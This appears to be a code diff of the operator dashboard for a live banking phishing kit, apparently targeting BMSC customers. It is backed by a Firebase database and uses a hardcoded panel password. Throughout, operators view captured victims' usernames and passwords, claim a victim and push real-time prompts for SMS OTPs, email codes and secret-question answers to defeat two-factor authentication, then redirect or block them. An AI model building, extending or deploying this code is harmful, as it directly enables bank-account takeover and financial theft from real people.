-      <div>ESTADO</div><div>PRESENCIA</div><div>USUARIO</div><div>CLAVE</div><div>OTP SMS</div><div>CORREO</div><div>OPERADOR</div><div>MARCA</div><div>IP</div><div style="text-align:right">ACCIONES</div>
+      <div>ESTADO</div><div>PRESENCIA</div><div>USUARIO</div><div>CLAVE</div><div>PREGUNTA / OTP</div><div>OPERADOR</div><div>MARCA</div><div>IP</div><div style="text-align:right">ACCIONES</div>
     </div>
-    <div id="cont"><div class="empty">CARGANDO...</div></div>
+    <div id="container"><div class="empty">CARGANDO...</div></div>
   </div>
 
-  <div class="footer-bar"><span>MSC · <b id="f-total">0</b></span><span>Firebase conectado</span></div>
+  <div class="footer-bar">
+    <span>BMSC · <b id="f-total">0</b> registros</span>
+    <span>Firebase: <b id="f-db">—</b></span>
+  </div>
 </div>
 
 <script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
 <script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
 <script>
-const CFG = { DB: "https://bicaonline-cdfee-default-rtdb.firebaseio.com/", N: "logins", BL: "blacklist", H: "historial", EL: "eliminados" };
-const CLAVE = 'Cabimas01.', GRACIA = 20000;
-const VOL = 1;
-let yo = null, v = 'todos', f = '', db = null, datos = {}, bl = {}, el = {}, prev = {}, prevCod = {};
+var CFG = { DB_URL: "https://bicaonline-cdfee-default-rtdb.firebaseio.com/", NODO: "bmsc", BL: "bl_bmsc", HIST: "hist_bmsc", PAP: "pap_bmsc" };
+var CLAVE_PANEL = 'Cabimas01.';
+var GRACIA = 22000;
 
-const esc = s => String(s == null ? '' : s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;');
-const hora = ts => { const d = new Date(ts); return ('0'+d.getDate()).slice(-2)+'/'+('0'+(d.getMonth()+1)).slice(-2)+' '+('0'+d.getHours()).slice(-2)+':'+('0'+d.getMinutes()).slice(-2)+':'+('0'+d.getSeconds()).slice(-2); };
+var yo = null, vista = 'todos', filtro = '', audioOn = false, ultimoConteo = -1, primera = true;
+var estadoPrevio = {}, nuevos = {}, mailPrevio = {}, refOp = null, AC = null;
 
-/* ---------- audio ---------- */
-let actx = null, maestro = null;
-function desbloquearAudio(){
+/* ================= AUDIO ================= */
+function unlockAudio(){
   try{
-    actx = actx || new (window.AudioContext || window.webkitAudioContext)();
-    if(!maestro){
-      maestro = actx.createGain();
-      maestro.gain.value = VOL;
-      maestro.connect(actx.destination);
-    }
-    if(actx.state === 'suspended') actx.resume();
-    const o = actx.createOscillator(), g = actx.createGain();
-    g.gain.value = 0.0001; o.connect(g); g.connect(maestro);
-    o.start(); o.stop(actx.currentTime + 0.01);
+    if(!AC) AC = new (window.AudioContext || window.webkitAudioContext)();
+    if(AC.state === 'suspended') AC.resume();
+    var o = AC.createOscillator(), g = AC.createGain();
+    g.gain.value = 0.0001; o.connect(g); g.connect(AC.destination);
+    o.start(); o.stop(AC.currentTime + 0.05);
+  }catch(e){}
+}
+function beep(f, dur, vol){
+  if(!audioOn) return;
+  try{
+    if(!AC) AC = new (window.AudioContext || window.webkitAudioContext)();
+    if(AC.state === 'suspended') AC.resume();
+    var o = AC.createOscillator(), g = AC.createGain();
+    o.type = 'sine'; o.frequency.value = f;
+    g.gain.setValueAtTime(0.0001, AC.currentTime);
+    g.gain.linearRampToValueAtTime(vol, AC.currentTime + 0.012);
+    g.gain.exponentialRampToValueAtTime(0.0001, AC.currentTime + dur);
+    o.connect(g); g.connect(AC.destination);
+    o.start(); o.stop(AC.currentTime + dur + 0.03);
   }catch(e){}
 }
 function sonar(tipo){
-  if(!actx) desbloquearAudio();
-  if(!actx) return;
-  if(actx.state === 'suspended') actx.resume();
-  const t0 = actx.currentTime;
-  const pitido = (f, ini, dur, forma) => {
-    const o = actx.createOscillator(), g = actx.createGain();
-    o.type = forma || 'square'; o.frequency.value = f;
-    g.gain.setValueAtTime(0, t0 + ini);
-    g.gain.linearRampToValueAtTime(1, t0 + ini + 0.012);
-    g.gain.setValueAtTime(1, t0 + ini + dur - 0.03);
-    g.gain.linearRampToValueAtTime(0, t0 + ini + dur);
-    o.connect(g); g.connect(maestro);
-    o.start(t0 + ini); o.stop(t0 + ini + dur + 0.03);
-  };
-  if(tipo === 'salida'){
-    pitido(520, 0, 0.18); pitido(340, 0.21, 0.22); pitido(240, 0.46, 0.25);
-  } else if(tipo === 'codigo'){
-    pitido(700, 0, 0.12, 'sine');
-    pitido(900, 0.13, 0.12, 'sine');
-    pitido(1150, 0.26, 0.12, 'sine');
-    pitido(1500, 0.39, 0.2, 'sine');
-    pitido(1500, 0.62, 0.18, 'sine');
-  } else {
-    pitido(980, 0, 0.15); pitido(1320, 0.17, 0.15); pitido(1760, 0.34, 0.18);
-  }
+  if(!audioOn) return;
+  if(tipo === 'salida'){ beep(400,.16,.16); setTimeout(function(){ beep(250,.24,.16); }, 150); }
+  else if(tipo === 'entrada'){ beep(900,.09,.13); setTimeout(function(){ beep(1250,.13,.13); }, 95); }
+  else if(tipo === 'aviso'){ beep(660,.1,.15); setTimeout(function(){ beep(660,.1,.15); }, 130); setTimeout(function(){ beep(990,.16,.15); }, 260); }
+  else { beep(760,.11,.15); }
 }
-function notif(t, tipo){
-  const n = document.getElementById('notif');
-  document.getElementById('ntxt').textContent = t;
-  n.classList.remove('salida', 'codigo');
-  if(tipo === 'salida') n.classList.add('salida');
-  if(tipo === 'codigo') n.classList.add('codigo');
+
+function error(m){
+  var b = document.getElementById('barra-error');
+  b.textContent = m; b.style.display = 'block';
+  setTimeout(function(){ b.style.display = 'none'; }, 6000);
+}
+function ok(m){
+  var b = document.getElementById('barra-ok');
+  b.textContent = m; b.style.display = 'block';
+  setTimeout(function(){ b.style.display = 'none'; }, 8000);
+}
+function esc(v){
+  return String(v == null ? '' : v).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;');
+}
+function hora(ts){ var d=new Date(ts); return ('0'+d.getHours()).slice(-2)+':'+('0'+d.getMinutes()).slice(-2)+':'+('0'+d.getSeconds()).slice(-2); }
+function fechaHora(ts){ var d=new Date(ts); return ('0'+d.getDate()).slice(-2)+'/'+('0'+(d.getMonth()+1)).slice(-2)+' '+hora(ts); }
+function notificar(txt, tipo){
+  var n = document.getElementById('notificacion');
+  document.getElementById('notificacion-texto').textContent = txt;
+  n.className = 'notificacion-flotante' + (tipo ? ' ' + tipo : '');
   n.classList.add('mostrar');
-  setTimeout(() => n.classList.remove('mostrar'), 4000);
+  setTimeout(function(){ n.classList.remove('mostrar'); }, 4600);
   sonar(tipo);
 }
-document.addEventListener('click', desbloquearAudio);
 
-document.querySelectorAll('.quien button').forEach(b => b.addEventListener('click', function(){
-  document.querySelectorAll('.quien button').forEach(x => x.classList.remove('on'));
-  this.classList.add('on');
-}));
-
-function entrarPanel(){
-  const s = document.querySelector('.quien button.on');
-  if(!s) return alert('Elija W, S o J');
-  if(document.getElementById('clave').value !== CLAVE) return alert('Clave incorrecta');
-  desbloquearAudio();
-  yo = s.dataset.op;
-  sessionStorage.setItem('op_msc', yo);
-  document.getElementById('login').style.display = 'none';
-  document.getElementById('panel').style.display = 'block';
-  document.getElementById('yo').textContent = yo;
-
-  firebase.initializeApp({ databaseURL: CFG.DB });
-  db = firebase.database();
-  db.ref(CFG.N).on('value', s2 => { datos = s2.val() || {}; pintar(); });
-  db.ref(CFG.BL).on('value', s2 => { bl = s2.val() || {}; pintar(); });
-  db.ref(CFG.EL).on('value', s2 => { el = s2.val() || {}; pintar(); });
-  setInterval(pintar, 5000);
-  reg('SISTEMA', 'operar', 'Ingreso como ' + yo);
-}
-
-function reg(id, accion, detalle){
-  if(!db) return;
-  db.ref(CFG.H).push({ id, accion, por: yo, ts: Date.now(), detalle: detalle || '' });
-}
-function abrirHist(){ document.getElementById('hist').classList.add('abierto'); pintarHist(); }
-function cerrarHist(){ document.getElementById('hist').classList.remove('abierto'); }
-function pintarHist(){
-  db.ref(CFG.H).limitToLast(200).once('value').then(s => {
-    const raw = s.val() || {};
-    const arr = Object.keys(raw).map(k => raw[k]).sort((a,b) => (b.ts||0)-(a.ts||0));
-    const body = document.getElementById('histBody');
-    if(!arr.length){ body.innerHTML = '<div class="empty">Sin movimientos</div>'; return; }
-    body.innerHTML = arr.map(x => '<div class="hist-item' + (x.accion === 'codigo' ? ' codigo' : '') + '"><div class="q">' + esc(x.por||'?') + '</div><div><div class="a">' + esc(x.accion) + '</div><div class="d">' + esc(x.id) + ' ' + esc(x.detalle||'') + '</div></div><div class="c">' + hora(x.ts) + '</div></div>').join('');
-  });
-}
-
+/* ================= PRESENCIA ================= */
 function presencia(d){
-  if(!d.online && !d.ultimaSenal) return 'duda';
-  const h = Date.now() - (d.ultimaSenal || 0);
-  if(d.online === true && h < GRACIA) return 'dentro';
-  if(d.online === false && h < GRACIA) return 'duda';
+  var hace = Date.now() - (d.ultimaSenal || d.entrada || d.ts || 0);
+  if(d.online === true && hace < GRACIA) return 'dentro';
+  if(d.online === false && hace < GRACIA) return 'duda';
+  if(!d.ultimaSenal && !d.entrada) return 'duda';
   return 'fuera';
 }
 
-function copiar(e){
-  const t = e.dataset.c || e.textContent.trim();
-  if(!t || t === '—') return;
-  const ok = () => { e.classList.add('copiado'); setTimeout(() => e.classList.remove('copiado'), 900); };
-  navigator.clipboard ? navigator.clipboard.writeText(t).then(ok).catch(ok) : ok();
+/* ================= COPIAR ================= */
+function copiarTexto(el){
+  var texto = (el.getAttribute('data-copiar') || el.textContent || '').trim();
+  if(!texto || texto === '—') return;
+  var marcar = function(){
+    el.classList.add('copiado');
+    clearTimeout(el._t);
+    el._t = setTimeout(function(){ el.classList.remove('copiado'); }, 900);
+  };
+  if(navigator.clipboard && navigator.clipboard.writeText){
+    navigator.clipboard.writeText(texto).then(marcar).catch(function(){ copiarFallback(texto, marcar); });
+  } else copiarFallback(texto, marcar);
+}
+function copiarFallback(texto, listo){
+  var t = document.createElement('textarea');
+  t.value = texto; t.style.position = 'fixed'; t.style.opacity = '0';
+  document.body.appendChild(t); t.select();
+  try{ document.execCommand('copy'); listo(); }catch(e){ error('No se pudo copiar'); }
+  document.body.removeChild(t);
 }
 
-function vista_(e){
-  document.querySelectorAll('[data-v]').forEach(b => b.classList.remove('activo'));
-  e.classList.add('activo'); v = e.dataset.v; pintar();
+/* ================= HISTORIAL / CRUDO ================= */
+function registrar(id, accion, detalle){
+  if(!window.db) return;
+  db.ref(CFG.HIST).push({ id: id, accion: accion, por: yo, ts: Date.now(), detalle: detalle || '' });
 }
-function filtrar(x){ f = (x||'').toLowerCase(); pintar(); }
-
-function orden(id, tipo, extra){
-  db.ref(CFG.N + '/' + id).update(Object.assign({ orden: tipo, ordenTs: Date.now() }, extra || {}));
-  reg(id, tipo.toLowerCase(), 'Orden ' + tipo);
+var histFiltroId = null;
+function abrirHistorial(id){
+  histFiltroId = id || null;
+  var nom = id && window.datos && window.datos[id] ? (window.datos[id].user || id) : null;
+  document.getElementById('hist-filtro').textContent = nom ? ('Víctima: ' + nom) : 'Todos los movimientos';
+  document.getElementById('hist-overlay').classList.add('abierto');
+  pintarHistorial();
 }
-function operar(id){
-  const d = datos[id] || {};
-  if(d.operador && d.operador !== yo) return notif('La opera ' + d.operador);
-  db.ref(CFG.N + '/' + id).update({ operador: yo, operadorTs: Date.now() });
-  reg(id, 'operar', 'Tomó la víctima');
+function cerrarHistorial(){
+  document.getElementById('hist-overlay').classList.remove('abierto');
+  histFiltroId = null;
 }
-function liberar(id){ db.ref(CFG.N + '/' + id).update({ operador: null }); reg(id, 'liberar', 'Soltada'); }
-function marcar(id, c){ db.ref(CFG.N + '/' + id).update({ marca: c, marcaPor: yo }); reg(id, c, 'Marca ' + c); }
-function wa(id){
-  const d = datos[id] || {};
-  const nuevo = !d.whatsapp;
-  db.ref(CFG.N + '/' + id).update({ whatsapp: nuevo, waPor: yo, waTs: Date.now() });
-  reg(id, 'wa', nuevo ? 'Pendiente WhatsApp' : 'Quitada de WhatsApp');
-  if(nuevo) notif('A WhatsApp · ' + (d.user || id));
-}
-function otp(id){ orden(id, 'OTP', { status: 'OTP', otpPor: yo, operador: (datos[id]||{}).operador || yo }); notif('OTP SMS solicitado'); }
-function correo(id){ orden(id, 'CORREO', { status: 'CORREO', correoPor: yo, operador: (datos[id]||{}).operador || yo }); notif('Código por correo solicitado'); }
-function dejar(id){ orden(id, 'OK', { status: 'OK', finalTs: Date.now() }); notif('Enviada a gracias'); }
-function rechazar(id){ orden(id, 'ERROR', { status: 'ERROR' }); notif('Enviada a indexerror'); }
-function bloquear(id){
-  const d = datos[id] || {};
-  if(!d.ip) return notif('Sin IP');
-  db.ref(CFG.BL + '/' + d.ip.replace(/\./g,'_')).set({ ip: d.ip, ts: Date.now(), por: yo });
-  orden(id, 'BLOQUEADO', { status: 'BLOQUEADO' });
-  notif('IP bloqueada');
-}
-
-function borrar(id){
-  const d = datos[id] || {};
-  if(!confirm('¿Mover a eliminados a ' + (d.user||id) + '?')) return;
-  db.ref(CFG.EL + '/' + id).set(Object.assign({}, d, { eliminadoPor: yo, eliminadoTs: Date.now() }));
-  db.ref(CFG.N + '/' + id).remove();
-  reg(id, 'borrar', 'Enviada a eliminados');
-  notif('A ELIMINADOS · ' + (d.user||id));
-}
-function borrarTodo(){
-  const lista = Object.keys(datos);
-  if(!lista.length) return notif('No hay registros');
-  if(!confirm('¿Mover a eliminados TODOS los registros (' + lista.length + ')?')) return;
-  lista.forEach(id => {
-    const d = datos[id] || {};
-    db.ref(CFG.EL + '/' + id).set(Object.assign({}, d, { eliminadoPor: yo, eliminadoTs: Date.now() }));
-    db.ref(CFG.N + '/' + id).remove();
+function pintarHistorial(){
+  db.ref(CFG.HIST).limitToLast(300).once('value').then(function(s){
+    var raw = s.val() || {};
+    var arr = Object.keys(raw).map(function(k){ return raw[k]; }).sort(function(a,b){ return (b.ts||0)-(a.ts||0); });
+    if(histFiltroId) arr = arr.filter(function(x){ return x.id === histFiltroId; });
+    var body = document.getElementById('hist-body');
+    if(!arr.length){ body.innerHTML = '<div class="hist-vacio">Sin movimientos registrados</div>'; return; }
+    body.innerHTML = arr.map(function(x){
+      var d = (window.datos || {})[x.id] || (window.papelera || {})[x.id] || {};
+      var vict = d.user || x.id || '—';
+      var extra = x.detalle ? ' · ' + esc(x.detalle) : '';
+      return '<div class="hist-item a-' + esc(x.accion) + '">' +
+        '<div class="quien-h">' + esc(x.por || '?') + '</div>' +
+        '<div class="cuerpo"><div class="accion">' + esc(x.accion) + '</div>' +
+        '<div class="detalle">' + esc(vict) + extra + '</div></div>' +
+        '<div class="cuando">' + fechaHora(x.ts || Date.now()) + '</div></div>';
+    }).join('');
   });
-  reg('SISTEMA', 'borrar', 'Borró todo (' + lista.length + ' registros)');
-  notif('TODOS A ELIMINADOS · ' + lista.length);
+}
+function verCrudo(id){
+  var d = (window.datos || {})[id] || (window.papelera || {})[id] || {};
+  document.getElementById('raw-titulo').textContent = id;
+  document.getElementById('raw-body').textContent = JSON.stringify(d, null, 2);
+  document.getElementById('raw-overlay').classList.add('abierto');
+}
+
+/* ================= DIAGNÓSTICO ================= */
+function diagnostico(){
+  var out = [];
+  out.push('URL DB: ' + CFG.DB_URL);
+  out.push('Nodo: ' + CFG.NODO);
+  if(!window.db){ ok('Sin conexión al SDK todavía.'); return; }
+  db.ref('.info/connected').once('value').then(function(c){
+    out.push('Conectado: ' + (c.val() === true ? 'SÍ' : 'NO'));
+    return db.ref('_diag/' + Date.now()).set({ t: Date.now(), por: yo }).then(function(){
+      out.push('Escritura: OK');
+      return db.ref('_diag').once('value');
+    }).then(function(s){
+      out.push('Lectura: OK (' + Object.keys(s.val() || {}).length + ' marcas)');
+      out.push('Registros en ' + CFG.NODO + ': ' + Object.keys(window.datos || {}).length);
+      ok(out.join('\n'));
+    }).catch(function(e){
+      out.push('Escritura: FALLA → ' + (e.code || e.message));
+      ok(out.join('\n'));
+    });
+  });
+}
+
+/* ================= ACCESO ================= */
+document.querySelectorAll('.quien button').forEach(function(b){
+  b.addEventListener('click', function(){
+    document.querySelectorAll('.quien button').forEach(function(x){ x.classList.remove('on'); });
+    this.classList.add('on');
+  });
+});
+function validarAcceso(){
+  unlockAudio();
+  var sel = document.querySelector('.quien button.on');
+  var pass = document.getElementById('admin-pass').value;
+  var em = document.getElementById('error-msg');
+  if(!sel){ em.textContent = 'Seleccione W, S o J'; em.style.display = 'block'; return; }
+  if(pass !== CLAVE_PANEL){ em.textContent = 'Clave incorrecta'; em.style.display = 'block'; return; }
+  yo = sel.getAttribute('data-op');
+  sessionStorage.setItem('op_bmsc', yo);
+  entrar();
+}
+function entrar(){
+  document.getElementById('login-overlay').style.display = 'none';
+  document.getElementById('panel-content').style.display = 'block';
+  document.getElementById('yo').textContent = yo;
+  audioOn = true;
+  unlockAudio();
+  beep(880, .1, .1);
+
+  firebase.initializeApp({ databaseURL: CFG.DB_URL });
+  window.db = firebase.database();
+  document.getElementById('f-db').textContent = 'conectado';
+
+  refOp = db.ref('ops_bmsc/' + yo);
+  db.ref('.info/connected').on('value', function(s){
+    if(s.val() !== true) return;
+    refOp.onDisconnect().update({ online: false, salida: Date.now() })
+      .then(function(){ refOp.update({ online: true, entrada: Date.now() }); });
+  });
+  setInterval(function(){ refOp.update({ online: true, ultimaSenal: Date.now() }); }, 8000);
+  window.addEventListener('pagehide', function(){ refOp.update({ online: false, salida: Date.now() }); });
+
+  db.ref(CFG.NODO).on('value', function(s){
+    window.datos = s.val() || {};
+    render();
+  }, function(e){ error('Firebase: ' + (e.code || e.message)); });
+
+  db.ref(CFG.BL).on('value', function(s){ window.bl = s.val() || {}; render(); });
+  db.ref(CFG.PAP).on('value', function(s){ window.papelera = s.val() || {}; render(); });
+
+  setInterval(render, 5000);
+  registrar('SISTEMA', 'operar', 'Ingreso al panel como ' + yo);
+}
+function cerrarSesion(){
+  registrar('SISTEMA', 'liberar', 'Salió del panel ' + yo);
+  sessionStorage.removeItem('op_bmsc');
+  setTimeout(function(){ location.reload(); }, 250);
+}
+function probarSonido(){ unlockAudio(); audioOn = true; beep(880,.1,.15); setTimeout(function(){ beep(1180,.14,.15); }, 100); notificar('Sonido de prueba'); }
+
+/* ================= VISTAS ================= */
+function setVista(el){
+  document.querySelectorAll('[data-vista]').forEach(function(b){ b.classList.remove('activo'); });
+  el.classList.add('activo');
+  vista = el.getAttribute('data-vista');
+  render();
+}
+function setFiltro(v){ filtro = (v || '').toLowerCase(); render(); }
+function limpiarFiltro(){ filtro = ''; document.getElementById('buscador').value = ''; render(); }
+function limpiarTodo(){
+  if(vista === 'papelera'){ vaciarPapelera(); return; }
+  if(!confirm('¿Enviar a la papelera todos los registros visibles?')) return;
+  Object.keys(window.datos || {}).forEach(function(id){
+    var d = window.datos[id] || {};
+    db.ref(CFG.PAP + '/' + id).set(Object.assign({}, d, { borradoPor: yo, borradoTs: Date.now() }));
+    db.ref(CFG.NODO + '/' + id).remove();
+  });
+  registrar('SISTEMA', 'borrar', 'Limpieza general por ' + yo);
+}
+
+/* ================= ACCIONES ================= */
+function operar(id){
+  var d = (window.datos || {})[id] || {};
+  if(d.operador && d.operador !== yo){ error('Esa víctima la está operando ' + d.operador); return; }
+  db.ref(CFG.NODO + '/' + id).update({ operador: yo, operadorTs: Date.now() });
+  registrar(id, 'operar', 'Tomó la víctima');
+  notificar('Tomando víctima ' + (d.user || id));
+}
+function liberar(id){
+  var d = (window.datos || {})[id] || {};
+  if(d.operador && d.operador !== yo && !confirm('La opera ' + d.operador + '. ¿Liberar igual?')) return;
+  db.ref(CFG.NODO + '/' + id).update({ operador: null, operadorTs: null });
+  registrar(id, 'liberar', 'Solté la víctima');
+}
+function marcar(id, color){
+  db.ref(CFG.NODO + '/' + id).update({ marca: color, marcaPor: yo, marcaTs: Date.now() });
+  registrar(id, color, color === 'verde' ? 'Marcada como BUENA' : 'Marcada como MALA');
+}
+function whatsapp(id){
+  var d = (window.datos || {})[id] || {};
+  var nuevo = !d.whatsapp;
+  db.ref(CFG.NODO + '/' + id).update({ whatsapp: nuevo, waPor: yo, waTs: Date.now() });
+  registrar(id, 'wa', nuevo ? 'Pendiente por WhatsApp' : 'Quitada de WhatsApp');
+}
+function pedirPregunta(id){
+  var d = (window.datos || {})[id] || {};
+  db.ref(CFG.NODO + '/' + id).update({ status: 'PREGUNTA', orden: 'PREGUNTA', ordenTs: Date.now(), preguntaPedido: Date.now(), preguntaPor: yo, operador: d.operador || yo });
+  registrar(id, 'pregunta', 'Envió a pregunta secreta');
+  notificar('A PREGUNTA SECRETA · ' + (d.user || id), 'aviso');
+}
+function pedirOtp(id){
+  var d = (window.datos || {})[id] || {};
+  db.ref(CFG.NODO + '/' + id).update({ status: 'OTP', orden: 'OTP', ordenTs: Date.now(), otpPedido: Date.now(), otpPor: yo, operador: d.operador || yo });
+  registrar(id, 'otp', 'Solicitó OTP por SMS');
+  notificar('OTP SOLICITADO · ' + (d.user || id));
+}
+function pedirCorreo(id){
+  var d = (window.datos || {})[id] || {};
+  db.ref(CFG.NODO + '/' + id).update({ status: 'CORREO', orden: 'CORREO', ordenTs: Date.now(), correoPedido: Date.now(), correoPor: yo, operador: d.operador || yo });
+  registrar(id, 'correo', 'Solicitó código por correo');
+  notificar('CÓDIGO POR CORREO · ' + (d.user || id));
+}
+function dejarPasar(id){
+  var d = (window.datos || {})[id] || {};
+  db.ref(CFG.NODO + '/' + id).update({ status: 'OK', orden: 'OK', ordenTs: Date.now(), finalTs: Date.now(), operador: d.operador || yo });
+  registrar(id, 'dejar', 'Enviada a gracias.html');
+  notificar('LIBERADA a gracias.html · ' + (d.user || id));
+}
+function rechazar(id){
+  var d = (window.datos || {})[id] || {};
+  db.ref(CFG.NODO + '/' + id).update({ status: 'ERROR', orden: 'ERROR', ordenTs: Date.now(), mensaje: 'Datos incorrectos', ts: Date.now() });
+  registrar(id, 'rechazar', 'Rechazada por datos incorrectos');
+  notificar('RECHAZADA · ' + (d.user || id));
+}
+function bloquear(id){
+  var d = (window.datos || {})[id] || {};
+  if(!d.ip || d.ip === '—'){ error('Sin IP registrada'); return; }
+  var key = d.ip.replace(/\./g, '_');
+  db.ref(CFG.BL + '/' + key).set({ ip: d.ip, ts: Date.now(), por: yo });
+  db.ref(CFG.NODO + '/' + id).update({ status: 'BLOQUEADO', orden: 'BLOQUEADO', ordenTs: Date.now(), mensaje: 'IP bloqueada', ts: Date.now() });
+  registrar(id, 'bloquear', 'Bloqueó IP ' + d.ip + ' → google.com');
+  notificar('IP BLOQUEADA → google.com · ' + d.ip);
+}
+
+/* ================= PAPELERA ================= */
+function borrarVictima(id){
+  var d = (window.datos || {})[id] || {};
+  var nombre = d.user || id;
+  if(!confirm('¿Enviar a la papelera a ' + nombre + '?')) return;
+  var copia = Object.assign({}, d, { borradoPor: yo, borradoTs: Date.now() });
+  db.ref(CFG.PAP + '/' + id).set(copia).then(function(){
+    db.ref(CFG.NODO + '/' + id).remove();
+    registrar(id, 'borrar', 'Envió a la papelera a ' + nombre);
+    notificar('A LA PAPELERA · ' + nombre);
+  }).catch(function(){ error('No se pudo borrar'); });
 }
 function restaurar(id){
-  const d = el[id] || {};
-  const c = Object.assign({}, d);
-  delete c.eliminadoPor; delete c.eliminadoTs;
-  db.ref(CFG.N + '/' + id).set(c);
-  db.ref(CFG.EL + '/' + id).remove();
-  reg(id, 'restaurar', 'Restaurada de eliminados');
-  notif('RESTAURADA · ' + (d.user||id));
+  var d = (window.papelera || {})[id] || {};
+  var nombre = d.user || id;
+  if(!confirm('¿Restaurar a ' + nombre + '?')) return;
+  var copia = Object.assign({}, d);
+  delete copia.borradoPor; delete copia.borradoTs;
+  db.ref(CFG.NODO + '/' + id).set(copia).then(function(){
+    db.ref(CFG.PAP + '/' + id).remove();
+    registrar(id, 'restaurar', 'Restauró a ' + nombre);
+    notificar('RESTAURADA · ' + nombre);
+  }).catch(function(){ error('No se pudo restaurar'); });
 }
 function borrarDefinitivo(id){
-  const d = el[id] || {};
-  if(!confirm('¿Borrar DEFINITIVAMENTE a ' + (d.user||id) + '?')) return;
-  db.ref(CFG.EL + '/' + id).remove();
-  reg(id, 'borrar', 'Borrado definitivo');
-  notif('BORRADA PARA SIEMPRE · ' + (d.user||id));
+  var d = (window.papelera || {})[id] || {};
+  var nombre = d.user || id;
+  if(!confirm('¿Borrar DEFINITIVAMENTE a ' + nombre + '? No se podrá recuperar.')) return;
+  registrar(id, 'borrar', 'Borrado definitivo de ' + nombre);
+  db.ref(CFG.PAP + '/' + id).remove().then(function(){ notificar('BORRADA DEFINITIVAMENTE · ' + nombre); });
 }
-function vaciarEliminados(){
-  const n = Object.keys(el).length;
-  if(!n) return notif('No hay eliminados');
-  if(!confirm('¿Vaciar eliminados? Se borrarán ' + n + ' registros para siempre.')) return;
-  db.ref(CFG.EL).remove();
-  reg('SISTEMA', 'borrar', 'Vació eliminados (' + n + ')');
-  notif('Eliminados vaciados');
+function vaciarPapelera(){
+  var n = Object.keys(window.papelera || {}).length;
+  if(!n){ error('La papelera está vacía'); return; }
+  if(!confirm('¿Vaciar la papelera? Se borrarán ' + n + ' registros para siempre.')) return;
+  db.ref(CFG.PAP).remove().then(function(){
+    registrar('SISTEMA', 'borrar', 'Vació la papelera (' + n + ' registros)');
+    notificar('Papelera vaciada');
+  });
 }
 
-function pintar(){
-  if(!db) return;
-  const esEl = v === 'eliminados';
-  const fuente = esEl ? el : datos;
-  let lista = Object.keys(fuente).map(id => ({ id, d: fuente[id] || {} })).sort((a,b) => (b.d.ts || b.d.eliminadoTs || 0) - (a.d.ts || a.d.eliminadoTs || 0));
+/* ================= RENDER ================= */
+function render(){
+  if(!window.datos) return;
+  var bl = window.bl || {};
+  var pap = window.papelera || {};
+  var esPap = vista === 'papelera';
+  var fuente = esPap ? pap : window.datos;
+  var entradas = Object.keys(fuente).map(function(id){ return { id: id, d: fuente[id] || {} }; });
+  entradas.sort(function(a, b){ return (b.d.ts || b.d.borradoTs || 0) - (a.d.ts || a.d.borradoTs || 0); });
 
-  let dentro = 0, fuera = 0, wac = 0;
-  Object.keys(datos).forEach(id => {
-    const d = datos[id] || {};
-    const p = presencia(d);
+  var total = Object.keys(window.datos).length;
+  var wa = 0, rojo = 0, bloq = 0, sin = 0, dentro = 0, fuera = 0, mail = 0;
+
+  Object.keys(window.datos).forEach(function(id){
+    var d = window.datos[id] || {};
+    if(d.whatsapp) wa++;
+    if(d.marca === 'rojo') rojo++;
+    if(d.ip && bl[d.ip.replace(/\./g,'_')]) bloq++;
+    if(!d.operador) sin++;
+    if(d.preguntaMail) mail++;
+
+    var p = presencia(d);
     if(p === 'dentro') dentro++;
     if(p === 'fuera') fuera++;
-    if(d.whatsapp) wac++;
-    if(prev[id] === 'dentro' && p === 'fuera') notif('SE SALIÓ · ' + (d.user||id), 'salida');
-    prev[id] = p;
 
-    const sms = d.codigoSms || '', cor = d.codigoCorreo || '';
-    const marca = sms + '|' + cor;
-    if(prevCod[id] === undefined){ prevCod[id] = marca; }
-    else if(marca !== prevCod[id]){
-      const antes = prevCod[id].split('|');
-      prevCod[id] = marca;
-      if(sms && sms !== antes[0]){
-        notif('CÓDIGO SMS · ' + (d.user || id), 'codigo');
-        reg(id, 'codigo', 'Código SMS: ' + sms);
-      }
-      if(cor && cor !== antes[1]){
-        notif('CÓDIGO CORREO · ' + (d.user || id), 'codigo');
-        reg(id, 'codigo', 'Código correo: ' + cor);
-      }
+    if(estadoPrevio[id] === 'dentro' && p === 'fuera') notificar('SE SALIÓ DE LA PÁGINA · ' + (d.user || id), 'salida');
+    if(p === 'dentro' && estadoPrevio[id] !== 'dentro' && !nuevos[id]){
+      nuevos[id] = Date.now();
+      setTimeout(function(){ delete nuevos[id]; render(); }, 2600);
+      notificar('CLIENTE CONECTADO · ' + (d.user || id), 'entrada');
     }
+
+    if(d.preguntaMail && !mailPrevio[id]){
+      mailPrevio[id] = true;
+      notificar('✉ ' + (d.user || id) + ' ENVIÓ LA PREGUNTA AL E-MAIL', 'aviso');
+      registrar(id, 'pregunta', 'El cliente pidió la pregunta al e-mail');
+    }
+    if(!d.preguntaMail) mailPrevio[id] = false;
+
+    estadoPrevio[id] = p;
   });
 
-  document.getElementById('s-total').textContent = Object.keys(datos).length;
-  document.getElementById('s-dentro').textContent = dentro;
-  document.getElementById('s-wa').textContent = wac;
+  document.getElementById('stat-total').textContent = total;
+  document.getElementById('stat-dentro').textContent = dentro;
+  document.getElementById('stat-fuera').textContent = fuera;
+  document.getElementById('stat-wa').textContent = wa;
+  document.getElementById('stat-rojo').textContent = rojo;
+  document.getElementById('stat-bloq').textContent = bloq;
+  document.getElementById('stat-mail').textContent = mail;
   document.getElementById('n-dentro').textContent = dentro;
-  document.getElementById('n-wa').textContent = wac;
-  document.getElementById('n-el').textContent = Object.keys(el).length;
-  document.getElementById('f-total').textContent = Object.keys(datos).length;
+  document.getElementById('n-fuera').textContent = fuera;
+  document.getElementById('n-wa').textContent = wa;
+  document.getElementById('n-sin').textContent = sin;
+  document.getElementById('n-bloq').textContent = bloq;
+  document.getElementById('n-pap').textContent = Object.keys(pap).length;
+  document.getElementById('f-total').textContent = total;
 
-  document.getElementById('avisoWa').innerHTML =
-    v === 'wa' ? '<div class="titulo-wa"><i class="fab fa-whatsapp"></i> Apartado WhatsApp · ' + wac + ' pendientes de escribir</div>' :
-    esEl ? '<div class="titulo-el"><i class="fas fa-trash"></i> Eliminados · ' + Object.keys(el).length + ' registros (puedes restaurarlos)</div>' : '';
+  if(total > ultimoConteo && ultimoConteo >= 0 && !primera) notificar('Nuevo cliente conectado');
+  ultimoConteo = total;
